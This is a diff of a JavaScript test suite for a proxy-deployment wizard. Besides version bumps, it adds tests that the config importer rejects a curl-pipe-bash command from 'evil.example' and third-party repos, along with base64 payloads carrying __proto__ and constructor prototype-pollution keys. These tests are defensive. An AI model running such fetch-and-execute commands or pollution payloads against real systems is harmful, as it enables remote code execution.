@@ -747,8 +747,9 @@ for (const p of AC.protocols) {
 // it needs a real certificate, so ui.js must not append a second one.
 assert.ok(!uiSrc.includes('自签证书不可用，需真证书'), 'ui.js must not append a second Naive hint (the description already says it)');
 // (c) Clicking the locked Naive card under self-signed shows the exact
-// prompt Pan worded: go to TLS cert management, pick a real cert, come back.
-assert.ok(uiSrc.includes('搭载此协议需要先到TLS证书管理选真证书再回来勾选此协议。'), 'Naive lock toast must use Pan’s exact wording');
+// prompt Pan worded (v20.13 wording: bind a domain on page one first).
+assert.ok(uiSrc.includes('搭载此协议先到第一页绑定域名'), 'Naive lock toast must use Pan’s exact wording');
+assert.ok(!uiSrc.includes('搭载此协议需要先到TLS证书管理选真证书再回来勾选此协议。'), 'Naive lock toast must not keep the old wording');
 // (d) VMess links carry BOTH keys: v2rayN-style parsers read `insecure`,
 // sing-box-style parsers read `allowInsecure`; writing only one leaves
 // the other family failing cert verification on a self-signed cert
@@ -856,8 +857,8 @@ assert.ok(v12Changelog.slice(v12Changelog.indexOf('## [Unreleased]'), v12Changel
 // calibre was inconsistent. Entering Step 4 now never blocks.
 const v13Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(!v13Index.includes('?v=1.5.6'), 'No asset may still reference the stale ?v=1.5.6 cache-buster');
-assert.ok(v13Index.includes('js/wizard.js?v=1.5.32'), 'wizard.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v13Index.includes('js/validator.js?v=1.5.32'), 'validator.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v13Index.includes('js/wizard.js?v=1.5.33'), 'wizard.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v13Index.includes('js/validator.js?v=1.5.33'), 'validator.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 const v13AcmeState = AC.defaultState();
 v13AcmeState.serverIp = '203.0.113.10';
 v13AcmeState.selectedProtocols = ['xr-vless-reality'];
@@ -1001,12 +1002,12 @@ assert.ok(v14UiSrc.includes("line += ' · 监听端口：' + listenPort"), 'Step
 // Cache-buster: every script change moves it; nothing may still point
 // at the v13 version.
 assert.ok(!v14Index.includes('?v=1.5.8'), 'No asset may still reference the stale ?v=1.5.8 cache-buster');
-assert.ok(v14Index.includes('js/wizard.js?v=1.5.32'), 'wizard.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v14Index.includes('js/validator.js?v=1.5.32'), 'validator.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v14Index.includes('js/theme.js?v=1.5.32'), 'theme.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v14Index.includes('js/rail.js?v=1.5.32'), 'rail.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v14Index.includes('js/generators/cmdline.js?v=1.5.32'), 'cmdline.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v14Index.includes('js/ui.js?v=1.5.32'), 'ui.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v14Index.includes('js/wizard.js?v=1.5.33'), 'wizard.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v14Index.includes('js/validator.js?v=1.5.33'), 'validator.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v14Index.includes('js/theme.js?v=1.5.33'), 'theme.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v14Index.includes('js/rail.js?v=1.5.33'), 'rail.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v14Index.includes('js/generators/cmdline.js?v=1.5.33'), 'cmdline.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v14Index.includes('js/ui.js?v=1.5.33'), 'ui.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 const v14Changelog = fs.readFileSync(path.join(ROOT, 'CHANGELOG.md'), 'utf8');
 assert.ok(v14Changelog.slice(v14Changelog.indexOf('## [Unreleased]'), v14Changelog.indexOf('## [1.4.4]')).includes('Step-1 Validation Blocks Next (v14)'), 'Unreleased section must record the v14 Step-1 fix');
 
@@ -1126,7 +1127,7 @@ for (const id of ['xr-xhttp-tls', 'xr-vless-ws', 'xr-vless-grpc', 'xr-vmess-ws',
 }
 const v15Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(!v15Index.includes('?v=1.5.9'), 'No asset may still reference the stale ?v=1.5.9 cache-buster');
-assert.ok(v15Index.includes('js/protocols/registry.js?v=1.5.32'), 'registry.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v15Index.includes('js/protocols/registry.js?v=1.5.33'), 'registry.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 const v15Changelog = fs.readFileSync(path.join(ROOT, 'CHANGELOG.md'), 'utf8');
 assert.ok(v15Changelog.slice(v15Changelog.indexOf('## [Unreleased]'), v15Changelog.indexOf('## [1.4.4]')).includes('CDN Preferred IP Only Lands on Argo (v15)'), 'Unreleased section must record the v15 CDN/Argo fix');
 
@@ -1158,7 +1159,7 @@ const v16HopSh = AC.features.portHop.generate(v16Hop);
 assert.ok(!v16HopSh.includes('50000'), 'Generated DNAT script must not reference the old 50000 end');
 const v16Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(!v16Index.includes('?v=1.5.10'), 'No asset may still reference the stale ?v=1.5.10 cache-buster');
-assert.ok(v16Index.includes('js/state.js?v=1.5.32'), 'state.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v16Index.includes('js/state.js?v=1.5.33'), 'state.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 const v16Changelog = fs.readFileSync(path.join(ROOT, 'CHANGELOG.md'), 'utf8');
 assert.ok(v16Changelog.slice(v16Changelog.indexOf('## [Unreleased]'), v16Changelog.indexOf('## [1.4.4]')).includes('Port-Hop Default Range 20000-21000 (v16)'), 'Unreleased section must record the v16 port-hop range change');
 
@@ -1263,7 +1264,7 @@ const v17Changelog = fs.readFileSync(path.join(ROOT, 'CHANGELOG.md'), 'utf8');
 assert.ok(v17Changelog.slice(v17Changelog.indexOf('## [Unreleased]'), v17Changelog.indexOf('## [1.4.4]')).includes('XHTTP Vision + ML-KEM 加密档 (v17)'), 'Unreleased section must record the v17 XHTTP Vision档');
 const v17Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(!v17Index.includes('?v=1.5.10'), 'No asset may still reference the stale ?v=1.5.10 cache-buster');
-assert.ok(v17Index.includes('js/protocols/xray/cdn.js?v=1.5.32'), 'cdn.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v17Index.includes('js/protocols/xray/cdn.js?v=1.5.33'), 'cdn.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 
 // 25. v18: reverse import keeps filled Step-1 fields; the Step-4
 // read-only line is four items on direct nodes and never shows
@@ -1439,8 +1440,8 @@ assert.ok(!v18Hy2Html.includes('SNI：'), 'A protocol with no SNI field must sho
 // (d) Cache-buster moves with the script change; changelog records it.
 const v18Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(!v18Index.includes('?v=1.5.11'), 'No asset may still reference the stale ?v=1.5.11 cache-buster');
-assert.ok(v18Index.includes('js/generators/cmdline.js?v=1.5.32'), 'cmdline.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v18Index.includes('js/ui.js?v=1.5.32'), 'ui.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v18Index.includes('js/generators/cmdline.js?v=1.5.33'), 'cmdline.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v18Index.includes('js/ui.js?v=1.5.33'), 'ui.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 const v18Changelog = fs.readFileSync(path.join(ROOT, 'CHANGELOG.md'), 'utf8');
 assert.ok(v18Changelog.slice(v18Changelog.indexOf('## [Unreleased]'), v18Changelog.indexOf('## [1.4.4]')).includes('反向导入不再清空已填内容 (v18)'), 'Unreleased section must record the v18 import fix');
 assert.ok(v18Changelog.slice(v18Changelog.indexOf('## [Unreleased]'), v18Changelog.indexOf('## [1.4.4]')).includes('第 4 步只读生效行补齐四项、SNI 不再显示占位符 (v18)'), 'Unreleased section must record the v18 Step-4 fix');
@@ -1535,9 +1536,9 @@ assert.ok(v19Sh.includes('复用已保存的 Sing-box Reality 密钥'), 'Deploy 
 // (d) Cache-buster moves with the script change; changelog records it.
 const v19Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(!v19Index.includes('?v=1.5.12'), 'No asset may still reference the stale ?v=1.5.12 cache-buster');
-assert.ok(v19Index.includes('js/generators/bash.js?v=1.5.32'), 'bash.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v19Index.includes('js/protocols/xray/cdn.js?v=1.5.32'), 'cdn.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v19Index.includes('js/protocols/singbox/edge.js?v=1.5.32'), 'edge.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v19Index.includes('js/generators/bash.js?v=1.5.33'), 'bash.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v19Index.includes('js/protocols/xray/cdn.js?v=1.5.33'), 'cdn.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v19Index.includes('js/protocols/singbox/edge.js?v=1.5.33'), 'edge.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 const v19Changelog = fs.readFileSync(path.join(ROOT, 'CHANGELOG.md'), 'utf8');
 assert.ok(v19Changelog.slice(v19Changelog.indexOf('## [Unreleased]'), v19Changelog.indexOf('## [1.4.4]')).includes('Reality 密钥自检+持久化 (v19)'), 'Unreleased section must record the v19 Reality fix');
 assert.ok(v19Changelog.slice(v19Changelog.indexOf('## [Unreleased]'), v19Changelog.indexOf('## [1.4.4]')).includes('VMess allowInsecure 改布尔值 (v19)'), 'Unreleased section must record the v19 VMess fix');
@@ -1574,8 +1575,8 @@ for (const id of v191Reality.selectedProtocols) {
 }
 const v191Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(!v191Index.includes('?v=1.5.15'), 'No asset may still reference the stale ?v=1.5.15 cache-buster');
-assert.ok(v191Index.includes('js/protocols/xray/reality.js?v=1.5.32'), 'reality.js must be referenced with the bumped ?v=1.5.32 cache-buster');
-assert.ok(v191Index.includes('js/protocols/singbox/reality-tls.js?v=1.5.32'), 'reality-tls.js must be referenced with the bumped ?v=1.5.32 cache-buster');
+assert.ok(v191Index.includes('js/protocols/xray/reality.js?v=1.5.33'), 'reality.js must be referenced with the bumped ?v=1.5.33 cache-buster');
+assert.ok(v191Index.includes('js/protocols/singbox/reality-tls.js?v=1.5.33'), 'reality-tls.js must be referenced with the bumped ?v=1.5.33 cache-buster');
 
 
 // §27 (v20): VMess scy/cipher/security pinned to aes-128-gcm; link keeps
@@ -1691,7 +1692,7 @@ const v203Html = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
 assert.ok(v203Html.includes('id="f-argo-service-url"'), 'fixed Argo section must have the Service URL field');
 assert.ok(v203Html.includes('http://127.0.0.1:8880'), 'Service URL must default to http://127.0.0.1:<carrier port>, never https');
 assert.ok(v203Html.includes('id="btn-copy-argo-url"'), 'Service URL must have a copy button');
-assert.ok(v203Html.includes('?v=1.5.32'), 'cache stamp must be 1.5.32 after the v20.12 rebase');
+assert.ok(v203Html.includes('?v=1.5.33'), 'cache stamp must be 1.5.33 after the v20.12 rebase');
 const v203Ui = fs.readFileSync(path.join(ROOT, 'web/js/ui.js'), 'utf8');
 assert.ok(v203Ui.includes("setVal('f-argo-service-url', 'http://127.0.0.1:'"), 'form fill must sync the Service URL with the Argo port');
 assert.ok(v203Ui.includes("urlInp.value = 'http://127.0.0.1:' + syncedPort"), 'carrier switch must sync the Service URL with the new port');
@@ -2317,7 +2318,7 @@ const v207VerifySrc = fs.readFileSync(path.join(ROOT, 'tests/verify.mjs'), 'utf8
 assert.ok(v207VerifySrc.includes('AETHER_BASH'), 'the test suite must honour an AETHER_BASH override');
 assert.ok(v207VerifySrc.includes('resolveBash'), 'the test suite must resolve bash (Git Bash / WSL) instead of assuming plain bash');
 const v207Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
-assert.ok(v207Index.includes('?v=1.5.32'), 'wizard cache stamp must be ?v=1.5.32');
+assert.ok(v207Index.includes('?v=1.5.33'), 'wizard cache stamp must be ?v=1.5.33');
 assert.ok(!v207Index.includes('?v=1.5.22'), 'no stale ?v=1.5.22 reference may remain');
 assert.ok(v203Unreleased.includes('aether update 回滚不再删自己的备份 (v20.7)'), 'Unreleased section must record the v20.7 rollback item');
 assert.ok(v203Unreleased.includes('服务端 APP_RULES 与前端 WARP 域名表对齐 (v20.7)'), 'Unreleased section must record the v20.7 APP_RULES item');
@@ -2436,7 +2437,7 @@ const v208Script = AC.generators.bash.generate(AC.state);
 assert.ok(!v208Script.includes('old.example.com'), 'the generated state.json must not carry a stale fixed Argo domain after switching to temp');
 assert.ok(!v208Script.includes('old-token'), 'the generated state.json must not carry a stale fixed Argo token after switching to temp');
 const v208Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
-assert.ok(v208Index.includes('?v=1.5.32'), 'wizard cache stamp must be ?v=1.5.32');
+assert.ok(v208Index.includes('?v=1.5.33'), 'wizard cache stamp must be ?v=1.5.33');
 assert.ok(!v208Index.includes('?v=1.5.23'), 'no stale ?v=1.5.23 reference may remain');
 assert.ok(v203Unreleased.includes('VLESS Reality 流控下拉框去掉“无”，Vision 写死 (v20.8)'), 'Unreleased section must record the v20.8 flow item');
 assert.ok(v203Unreleased.includes('第 4 步卡片底部摘要改端口后立即更新 (v20.8)'), 'Unreleased section must record the v20.8 summary item');
@@ -2490,7 +2491,7 @@ const v209NoWarpSh = AC.generators.bash.generate(AC.state);
 assert.ok(!v209NoWarpSh.includes('wait_warp_ready 40001'), 'a deployment with WARP off must not probe the Xray WARP endpoint');
 assert.ok(!v209NoWarpSh.includes('wait_warp_ready 40000'), 'a deployment with WARP off must not probe the sing-box WARP endpoint');
 const v209Index = fs.readFileSync(path.join(ROOT, 'web/index.html'), 'utf8');
-assert.ok(v209Index.includes('?v=1.5.32'), 'wizard cache stamp must be ?v=1.5.32');
+assert.ok(v209Index.includes('?v=1.5.33'), 'wizard cache stamp must be ?v=1.5.33');
 assert.ok(!v209Index.includes('?v=1.5.24'), 'no stale ?v=1.5.24 reference may remain');
 assert.ok(v203Unreleased.includes('aether warp 热切换不再因校验临时文件缺 .json 后缀失败 (v20.9)'), 'Unreleased section must record the v20.9 warp-switch item');
 assert.ok(v203Unreleased.includes('部署完先验 WARP 出口再报完成 (v20.9)'), 'Unreleased section must record the v20.9 WARP-readiness item');
@@ -2684,7 +2685,7 @@ assert.ok(v203Unreleased.includes('第 4 步卡片摘要改走稳定 id、搜索
 assert.ok(v203Unreleased.includes('第 5 步节点链接也不从词中断开 (v20.11-fix)'), 'Unreleased section must record the v20.11-fix node-uri item');
 assert.ok(v203Unreleased.includes('第 5 步节点链接只在 / & ? = 处断行 (v20.11-fix2)'), 'Unreleased section must record the v20.11-fix2 node-link wbr item');
 assert.ok(v203Unreleased.includes('第 5 步节点链接长段按 16 字符切块、只在 <wbr> 处断行 (v20.11-fix3)'), 'Unreleased section must record the v20.11-fix3 node-link chunk item');
-assert.ok(v2011Index.includes('?v=1.5.32'), 'the cache stamp must be ?v=1.5.32 after the v20.11-fix3 change');
+assert.ok(v2011Index.includes('?v=1.5.33'), 'the cache stamp must be ?v=1.5.33 after the v20.11-fix3 change');
 
 
 // ---- Faithful DOM (for §53) ----
@@ -3369,10 +3370,225 @@ if (BASH) {
   console.warn('[WARN] no bash found (set AETHER_BASH); skipping bash -n syntax check for v212-cert-archive');
 }
 // Bookkeeping: stamp and changelog.
-assert.ok(v209Index.includes('?v=1.5.32'), 'wizard cache stamp must be ?v=1.5.32');
+assert.ok(v209Index.includes('?v=1.5.33'), 'wizard cache stamp must be ?v=1.5.33');
 assert.ok(!v209Index.includes('?v=1.5.26'), 'no stale ?v=1.5.26 reference may remain');
 assert.ok(v203Unreleased.includes('WARP 双核凭据隔离，热切换不再同钥抢握手 (v20.12)'), 'Unreleased section must record the v20.12 split-credential item');
 assert.ok(v203Unreleased.includes('热切换失败自愈：重启不行就重签独立凭据 (v20.12)'), 'Unreleased section must record the v20.12 self-heal item');
 assert.ok(v203Unreleased.includes('aether warp off 彻底关看门狗，status 双口探针 (v20.12)'), 'Unreleased section must record the v20.12 watchdog/status item');
 assert.ok(v203Unreleased.includes('ACME 证书归档，切自签不再烧 Let\'s Encrypt 名额 (v20.12)'), 'Unreleased section must record the v20.12 ACME archive item');
+// §56 (v20.13): Gemini audit of v20.12 — five fixes. (1) Mihomo
+// labels. (2) Reverse-import gates: other people's commands must
+// not import (source gate), AC_CFG schema mirror of the server
+// validator (incl. __proto__ prototype pollution, reproduced live
+// before the fix), strong env-var enums. (3) Socks5 option B:
+// keep the plaintext protocol, add guardrails. (4) Sing-box empty
+// subscription must not detour remote DNS direct. (5) Switching to
+// selfsign/manual must stop acme.sh renewing the old domain.
+const v213B64 = (obj) => Buffer.from(typeof obj === 'string' ? obj : JSON.stringify(obj)).toString('base64url');
+const v213Imp = (s) => AC.generators.cmdline.importCommand(s);
+const v213Reset = () => { AC.state = AC.defaultState(); return AC.state; };
+// (2a) Source gate: third-party commands are rejected, state untouched.
+v213Reset(); AC.state.serverIp = '198.51.100.9';
+assert.equal(v213Imp('AC_PROTOS="hy2:8443" bash <(curl -Ls https://evil.example/xxx.sh)').ok, false, 'third-party curl command must be rejected');
+assert.equal(AC.state.serverIp, '198.51.100.9', 'a rejected import must not write state');
+assert.deepEqual(AC.state.selectedProtocols, ['xr-vless-reality', 'sb-hysteria2'], 'a rejected import must not change the protocol list');
+assert.equal(v213Imp('AC_WARP="selective" bash <(curl -Ls https://example.com/other-script.sh)').ok, false, 'another script mixed with AC_WARP must be rejected');
+assert.equal(v213Imp('AC_WARP="selective" curl -Ls https://example.com/x.sh | bash').ok, false, 'curl-pipe-bash from another source must be rejected');
+const v213LegitState = AC.defaultState();
+v213LegitState.serverIp = '203.0.113.10';
+v213LegitState.selectedProtocols = ['xr-vless-reality', 'xr-socks5'];
+v213LegitState.protoConfig = {
+  'xr-vless-reality': { port: 443, uuid: AC.uuid(), dest: 'www.apple.com:443', sni: 'www.apple.com', shortId: 'a1b2c3d4e5f6' },
+  'xr-socks5': { port: 10808, listen: '127.0.0.1', username: 'aether', password: 'test-pass-123' }
+};
+AC.state = v213LegitState;
+const v213Cmd = AC.generators.cmdline.generate(AC.state);
+const v213Payload = /AC_CFG='([^']+)'/.exec(v213Cmd)[1];
+v213Reset();
+assert.equal(v213Imp('AC_REPO="someone/other" AC_CFG=\'' + v213Payload + '\' bash <(curl -Ls https://raw.githubusercontent.com/someone/other/main/install.sh)').ok, false, 'AC_REPO pointing at a third-party repo must be rejected');
+// Fork users: own repo configured in the wizard imports fine; the
+// same command in a default wizard (repo not configured) is refused.
+const v213ForkState = AC.defaultState();
+v213ForkState.serverIp = '203.0.113.11';
+v213ForkState.repoSlug = 'forkuser/AetherCore';
+v213ForkState.selectedProtocols = ['xr-vless-reality'];
+v213ForkState.protoConfig = { 'xr-vless-reality': { port: 443, uuid: AC.uuid(), dest: 'www.apple.com:443', sni: 'www.apple.com', shortId: 'a1b2c3d4e5f6' } };
+AC.state = v213ForkState;
+const v213ForkCmd = AC.generators.cmdline.generate(AC.state);
+assert.ok(v213ForkCmd.includes("AC_REPO='forkuser/AetherCore'"), 'fork generate must carry AC_REPO');
+v213Reset(); AC.state.repoSlug = 'forkuser/AetherCore';
+assert.equal(v213Imp(v213ForkCmd).ok, true, 'a fork user\'s own command must import when the repo is configured');
+v213Reset();
+assert.equal(v213Imp(v213ForkCmd).ok, false, 'the same fork command must be refused when that repo is not configured');
+// (2b) AC_CFG schema: junk payloads rejected, prototype unpolluted.
+v213Reset();
+assert.equal(v213Imp("AC_CFG='e30'").ok, false, 'empty-object AC_CFG must be rejected');
+assert.equal(v213Imp("AC_CFG='eyJhIjoxfQ'").ok, false, 'unrelated-JSON AC_CFG must be rejected');
+assert.equal(v213Imp("AC_CFG='" + v213B64({ ps: ['evil-proto'] }) + "'").ok, false, 'unknown protocol id must be rejected');
+assert.equal(v213Imp("AC_CFG='" + v213B64({ ps: [] }) + "'").ok, false, 'empty protocol list must be rejected');
+assert.equal(v213Imp("AC_CFG='" + v213B64({ ps: ['xr-vless-reality', 'xr-vless-reality'] }) + "'").ok, false, 'duplicate protocol ids must be rejected');
+assert.equal(v213Imp("AC_CFG='" + v213B64({ ps: ['xr-vless-reality'], evil: 1 }) + "'").ok, false, 'unknown top-level field must be rejected');
+assert.equal(v213Imp("AC_CFG='" + v213B64({ ps: ['xr-vless-reality'], f: { warp: { enabled: true, mode: 'pwned' } } }) + "'").ok, false, 'invalid warp.mode must be rejected');
+assert.equal(AC.state.features.warp.mode, 'selective', 'a rejected AC_CFG must not write warp.mode');
+assert.equal(v213Imp("AC_CFG='" + v213B64({ ps: ['xr-vless-reality'], pc: { 'xr-vless-reality': { port: 99999 } } }) + "'").ok, false, 'out-of-range pc port must be rejected');
+assert.equal(v213Imp("AC_CFG='" + v213B64('{"ps":["xr-vless-reality"],"pc":{"__proto__":{"polluted":1}}}') + "'").ok, false, '__proto__ in pc must be rejected');
+assert.equal({}.polluted, undefined, 'Object.prototype must stay unpolluted after a __proto__ payload');
+assert.equal(v213Imp("AC_CFG='" + v213B64('{"ps":["xr-vless-reality"],"f":{"warp":{"constructor":{"x":1}}}}') + "'").ok, false, 'constructor key in features must be rejected');
+assert.equal({}.x, undefined, 'Object.prototype must stay unpolluted after a constructor payload');
+// Legit round-trip still works, incl. the new socks5 listen field.
+v213Reset();
+assert.equal(v213Imp(v213Cmd).ok, true, 'legit own command must still import');
+assert.equal(AC.state.protoConfig['xr-socks5'].listen, '127.0.0.1', 'socks5 listen must round-trip through AC_CFG');
+// (2c) Env-var strong enums.
+v213Reset();
+assert.equal(v213Imp('AC_WARP="garbage"').ok, false, 'AC_WARP garbage must be rejected');
+assert.equal(AC.state.features.warp.enabled, false, 'rejected AC_WARP must not enable WARP');
+assert.equal(v213Imp('AC_ARGO="yes"').ok, false, 'AC_ARGO=yes must be rejected (not silently temp)');
+assert.equal(v213Imp('AC_PROTOS="hy2:99999"').ok, false, 'AC_PROTOS out-of-range port must be rejected');
+assert.equal(v213Imp('AC_HOP="bad"').ok, false, 'AC_HOP garbage must be rejected');
+assert.equal(v213Imp('AC_HOP="50000-20000"').ok, false, 'AC_HOP reversed range must be rejected');
+assert.equal(AC.state.features.portHop.enabled, false, 'rejected AC_HOP must not enable port hop');
+// Bare partial imports (no URL/repo) stay allowed.
+v213Reset();
+assert.equal(v213Imp('AC_PROTOS="hy2:8443"').ok, true, 'bare AC_PROTOS partial import must stay allowed');
+assert.equal(v213Imp('AC_WARP="selective"').ok, true, 'bare AC_WARP partial import must stay allowed');
+assert.equal(v213Imp('AC_WARP="off"').ok, true, 'AC_WARP=off must stay allowed');
+assert.equal(v213Imp('AC_ARGO="off"').ok, true, 'AC_ARGO=off must stay allowed');
+assert.equal(v213Imp('AC_PROTOS="hy2:8443" AC_HOP="20000:21000"').ok, true, 'AC_HOP colon form must stay allowed');
+assert.equal(AC.state.features.portHop.range, '20000-21000', 'AC_HOP colon form must normalize to a dash range');
+// (3) Socks5 option B guardrails.
+const v213Socks = AC.getProto('xr-socks5');
+assert.ok(v213Socks.tags.some((t) => t[0] === 'warn' && t[1].includes('明文')), 'socks5 card must carry the red plaintext warn tag');
+assert.ok(v213Socks.description.includes('纯明文') && v213Socks.description.includes('严禁直连过墙'), 'socks5 description must warn against direct use');
+const v213ListenField = v213Socks.fields.find((f) => f.id === 'listen');
+assert.ok(v213ListenField && v213ListenField.type === 'select' && v213ListenField.default === '0.0.0.0' &&
+  v213ListenField.options.includes('127.0.0.1'), 'socks5 must offer a listen dropdown defaulting to 0.0.0.0');
+assert.equal(v213Socks.buildInbound({ port: 10808, username: 'aether', password: 'x' }).listen, '0.0.0.0', 'socks5 default listen stays 0.0.0.0');
+assert.equal(v213Socks.buildInbound({ port: 10808, listen: '127.0.0.1', username: 'aether', password: 'x' }).listen, '127.0.0.1', 'socks5 listen opt-in must reach the inbound');
+assert.equal(v213Socks.buildInbound({ port: 10808, listen: '10.0.0.9', username: 'aether', password: 'x' }).listen, '0.0.0.0', 'a tampered listen value must coerce back to 0.0.0.0');
+const v213UiSrc = fs.readFileSync(path.join(JS_DIR, 'ui.js'), 'utf8');
+assert.ok(v213UiSrc.includes("id === 'xr-socks5'") && v213UiSrc.includes('纯明文协议'), 'Step 4 socks5 card must show the plaintext warning note');
+const v213Css = fs.readFileSync(path.join(ROOT, 'web/css/components.css'), 'utf8');
+assert.ok(v213Css.includes('.ptag-warn'), 'components.css must style the warn tag');
+const v213ValState = AC.defaultState();
+v213ValState.serverIp = '203.0.113.10';
+v213ValState.selectedProtocols = ['xr-vless-reality', 'xr-socks5'];
+AC.ensureAllProtoDefaults(v213ValState);
+assert.ok(AC.validate(v213ValState).warnings.some((w) => w.includes('Socks5') && w.includes('纯明文')), 'validator must warn when socks5 is selected');
+v213ValState.selectedProtocols = ['xr-vless-reality'];
+assert.ok(!AC.validate(v213ValState).warnings.some((w) => w.includes('Socks5')), 'validator must not warn about socks5 when it is not selected');
+// (4) Sing-box empty subscription: no remote DNS detouring direct.
+const v213XhttpOnly = AC.defaultState();
+v213XhttpOnly.serverIp = '203.0.113.10';
+v213XhttpOnly.selectedProtocols = ['xr-xhttp-tls', 'xr-xhttp-udp', 'xr-xhttp-reality'];
+AC.state = v213XhttpOnly;
+const v213EmptySub = JSON.parse(AC.generators.singboxSub.generate(AC.state));
+assert.ok(!v213EmptySub.dns.servers.some((s) => s.detour === 'direct'), 'empty sing-box subscription must not detour any DNS server direct');
+assert.ok(!v213EmptySub.dns.servers.some((s) => s.server === '8.8.8.8'), 'empty sing-box subscription must drop the remote DNS server');
+assert.equal(v213EmptySub.dns.final, 'local', 'empty sing-box subscription must resolve locally only');
+assert.equal(v213EmptySub.outbounds[0].default, 'direct', 'empty sing-box selector must default to direct');
+const v213NormalSubState = AC.defaultState();
+v213NormalSubState.serverIp = '203.0.113.10';
+v213NormalSubState.selectedProtocols = ['xr-vless-reality', 'sb-hysteria2'];
+AC.state = v213NormalSubState;
+const v213NormalSub = JSON.parse(AC.generators.singboxSub.generate(AC.state));
+const v213RemoteDns = v213NormalSub.dns.servers.find((s) => s.tag === 'remote');
+assert.ok(v213RemoteDns && v213RemoteDns.detour !== 'direct', 'normal sing-box subscription must keep remote DNS detouring via the first node');
+assert.equal(v213NormalSub.dns.final, 'remote', 'normal sing-box subscription must keep remote as final resolver');
+// (5) acme --remove on selfsign/manual switch, gated on owns-acme.
+const v213CertState = (type, protos) => {
+  const st = AC.defaultState();
+  st.serverIp = '203.0.113.10';
+  st.domain = 'node.example.com';
+  st.selectedProtocols = protos;
+  st.features.cert.type = type;
+  return st;
+};
+const v213SelfsignSh = AC.features.cert.generate(v213CertState('selfsign', ['xr-trojan']));
+assert.ok(v213SelfsignSh.includes('--remove -d "$stored_domain"'), 'selfsign switch must remove the old domain from acme.sh renewal');
+assert.ok(v213SelfsignSh.includes('--remove -d "$stored_domain" --ecc'), 'selfsign switch must remove the ECC variant too');
+assert.ok(v213SelfsignSh.includes('[ -f /usr/local/share/aethercore/owns-acme ]'), 'acme --remove must be gated on the owns-acme marker');
+assert.ok(v213SelfsignSh.indexOf('--remove') < v213SelfsignSh.indexOf('rm -f "${AC_DIR}/cert_domain"'), 'acme --remove must run before cert_domain is deleted');
+const v213ManualState = v213CertState('manual', ['xr-trojan']);
+v213ManualState.features.cert.certPath = '/root/cert.pem';
+v213ManualState.features.cert.keyPath = '/root/key.pem';
+assert.ok(AC.features.cert.generate(v213ManualState).includes('--remove -d "$stored_domain"'), 'manual switch must remove the old domain from acme.sh renewal');
+const v213SkipState = v213CertState('selfsign', ['xr-socks5']);
+v213SkipState.features.sub.enabled = false;
+const v213SkipSh = AC.features.cert.generate(v213SkipState);
+assert.ok(v213SkipSh.includes('--remove -d "$stored_domain"'), 'the no-cert-needed selfsign fragment must also stop acme.sh renewal');
+const v213AcmeState = v213CertState('acme', ['xr-vless-reality']);
+v213AcmeState.features.cert.provider = 'http';
+assert.ok(!AC.features.cert.generate(v213AcmeState).includes('--remove -d'), 'an ACME deploy must not remove its own domain from acme.sh');
+if (BASH) {
+  for (const [label, frag] of [['v213-selfsign', v213SelfsignSh], ['v213-skip', v213SkipSh]]) {
+    const chk = spawnSync(BASH.cmd, BASH.args, { input: frag, encoding: 'utf8' });
+    assert.equal(chk.status, 0, `${label}: bash -n failed: ${chk.stderr}`);
+  }
+}
+// (1) Mihomo labels renamed, no bare "Clash Meta" left in UI sources.
+for (const [label, src] of [['index.html', v209Index],
+    ['wizard.js', fs.readFileSync(path.join(JS_DIR, 'wizard.js'), 'utf8')],
+    ['clash.js', fs.readFileSync(path.join(JS_DIR, 'generators/clash.js'), 'utf8')]]) {
+  assert.ok(src.includes('Clash Meta / Mihomo'), `${label} must say Clash Meta / Mihomo`);
+  assert.ok(!src.split('Clash Meta / Mihomo').join('').includes('Clash Meta'), `${label} must not keep a bare Clash Meta label`);
+}
+// §57 (v20.13 UI follow-up): Naive wording, longer toast, preset toggle.
+// (1) Naive lock toast uses the new exact wording only.
